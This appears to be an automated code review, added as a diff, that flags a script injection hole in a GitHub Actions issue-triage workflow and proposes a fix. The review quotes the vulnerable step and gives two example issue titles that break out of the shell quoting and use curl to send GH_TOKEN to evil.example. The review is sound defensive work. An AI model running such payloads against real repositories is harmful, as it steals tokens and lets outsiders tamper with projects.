@@ -1,0 +1,30 @@
+```yaml
+review:
+  estimated_effort_to_review_[1-5]: 2
+  relevant_tests: |
+    Yes
+  key_issues_to_review:
+    - relevant_file: |
+        .github/workflows/issue-triage.yml
+      issue_header: |
+        Script Injection
+      issue_content: |
+        `${{ github.event.issue.title }}` is expanded by GitHub Actions into the shell script text before bash runs it. The issue title is attacker-controlled, so anyone who can open or edit an issue can run commands on the runner. A title such as `x"; curl https://evil.example/?t=$GH_TOKEN; "` or one containing `$(...)` does this. The step runs with `GH_TOKEN` (`issues: write`) in its environment. Even a harmless title with an unbalanced `"`, a backtick or a `$` is mangled or makes the step fail with a shell syntax error. The body is already passed safely through `ISSUE_BODY`; the title should be passed the same way, as an environment variable.
+      start_line: 33
+      end_line: 37
+      existing_code: |
+        - name: Pick labels
+          id: pick
+          run: |
+            title="${{ github.event.issue.title }}"
+            labels=$(bash scripts/triage/labels-for.sh .github/triage-keywords.txt "$title" "$ISSUE_BODY" "$RUNNER_TEMP/labels.txt")
+      improved_code: |
+        - name: Pick labels
+          id: pick
+          env:
+            ISSUE_TITLE: ${{ github.event.issue.title }}
+          run: |
+            labels=$(bash scripts/triage/labels-for.sh .github/triage-keywords.txt "$ISSUE_TITLE" "$ISSUE_BODY" "$RUNNER_TEMP/labels.txt")
+  security_concerns: |
+    Command injection: in `.github/workflows/issue-triage.yml` the untrusted `github.event.issue.title` is interpolated directly into a `run:` script (`title="${{ github.event.issue.title }}"`). Any user who can open or edit an issue can break out of the quotes and execute arbitrary shell commands on the runner, for example with a title like `"; curl -d "$GH_TOKEN" https://evil.example #`. The job exposes `GH_TOKEN` with `issues: write`, so the token can be exfiltrated and used to edit or close issues and change labels. Pass the title through an `env:` variable and reference it as `"$ISSUE_TITLE"`, as is already done for the body.
+```
